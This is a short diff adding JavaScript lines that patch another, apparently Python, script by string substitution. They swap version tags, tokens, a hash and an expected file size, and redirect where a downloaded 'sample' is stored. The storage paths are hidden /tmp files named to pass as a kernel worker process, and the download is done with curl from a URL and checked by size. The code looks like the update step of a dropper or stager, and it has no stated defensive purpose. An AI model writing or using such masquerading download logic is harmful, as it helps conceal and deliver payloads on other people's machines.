@@ -1,0 +1,13 @@
+Y=Y.split('1107849').join('1116731');
+Y=F(Y,'mmrkhjurcsmwnzxj8yr4bbqx6f','co51euifnhqq0fg479tukc3hqe');
+Y=F(Y,'7c3c96448563cf9966489ade02495816aeb901fc309ca7ca551452d83c0d5e003','f851e5103689671e2f8d86f368bacf22bfa662279d08f61ea1303eb4e1bb503d');
+Y=F(Y,'SZ=7804806','SZ=7804781');
+Y=F(Y,'V100PT','V102ENV');
+Y=F(Y,'V100_SAMPLE_GONE','V102_SAMPLE_GONE');
+Y=F(Y,"S='/tmp/.kworker-u8-ac0e'","S='/tmp/.kworker-u8-ac0e-1116731'"+N+"S0='/tmp/.w102env-1116731/sample'"+N+"ST='/tmp/.k9r-st-1116731'");
+Y=F(Y,'if os.path.exists(S) and os.path.getsize(S)==SZ:','if os.path.exists(S0) and os.path.getsize(S0)==SZ:');
+Y=F(Y,"open(S,'rb')","open(S0,'rb')");
+Y=F(Y,"-o '+S+' '+URL","-o '+S0+' '+URL");
+Y=F(Y,'os.path.getsize(S) if os.path.exists(S)','os.path.getsize(S0) if os.path.exists(S0)');
+Y=F(Y,'if os.path.exists(S):','if os.path.exists(S0):');
+Y=F(Y,"out('V102ENV INT '","if not os.path.exists(S0[:S0.rfind('/')]):"+N+T+"os.makedirs(S0[:S0.rfind('/')])"+N+"out('V102ENV INT '");
